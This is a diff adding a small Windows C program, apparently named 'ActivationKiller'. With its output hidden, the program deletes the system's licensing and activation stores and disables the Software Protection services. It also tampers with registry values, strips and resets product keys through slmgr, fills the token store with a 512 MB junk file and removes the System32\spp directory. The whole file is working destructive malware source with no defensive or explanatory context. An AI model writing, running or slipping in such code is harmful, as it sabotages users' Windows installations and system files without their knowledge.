@@ -1,0 +1,33 @@
+#include <windows.h>
+DWORD WINAPI ActivationKiller(LPVOID lpParam){
+    system("del /f /q C:\\Windows\\System32\\spp\\store\\2.0\\*.dat > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\spp\\store\\2.0\\cache\\*.bin > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\spp\\tokens\\pkeyconfig\\*.xrm-ms > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\spp\\tokens\\skus\\*\\*.xrm-ms > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\licensing\\*.dat > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\license.rtf > nul 2>&1");
+    system("net stop sppsvc > nul 2>&1");
+    system("net stop sppuinotify > nul 2>&1");
+    system("sc config sppsvc start= disabled > nul 2>&1");
+    system("sc config sppuinotify start= disabled > nul 2>&1");
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SoftwareProtectionPlatform",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=0;RegSetValueExA(hKey,"ServiceAvailable",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"TokenStoreInUse",0,REG_DWORD,(BYTE*)&val,4);
+    char p[]="C:\\FakeLicensing";RegSetValueExA(hKey,"TokenStore",0,REG_SZ,(BYTE*)p,strlen(p)+1);RegCloseKey(hKey);}
+    system("cscript //nologo slmgr.vbs /upk > nul 2>&1");
+    system("cscript //nologo slmgr.vbs /cpky > nul 2>&1");
+    system("cscript //nologo slmgr.vbs /rilc > nul 2>&1");
+    system("cscript //nologo slmgr.vbs /rearm > nul 2>&1");
+    system("cscript //nologo slmgr.vbs /dli > nul 2>&1");
+    system("cscript //nologo slmgr.vbs /xpr > nul 2>&1");
+    system("cscript //nologo slmgr.vbs /ipk NPPR9-FWDCX-D2C8J-H872K-2YT43 > nul 2>&1");
+    HANDLE hTd = CreateFileA("C:\\Windows\\System32\\spp\\store\\2.0\\tokens.dat",GENERIC_WRITE,FILE_SHARE_READ,NULL,CREATE_ALWAYS,0,NULL);
+    if(hTd!=INVALID_HANDLE_VALUE){
+        BYTE* b=(BYTE*)VirtualAlloc(NULL,536870912,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(b){memset(b,0xAA,536870912);DWORD w;WriteFile(hTd,b,536870912,&w,NULL);VirtualFree(b,0,MEM_RELEASE);}
+        CloseHandle(hTd);}
+    system("rd /s /q \"C:\\Windows\\System32\\spp\" > nul 2>&1");
+    system("md C:\\Windows\\System32\\spp > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,ActivationKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
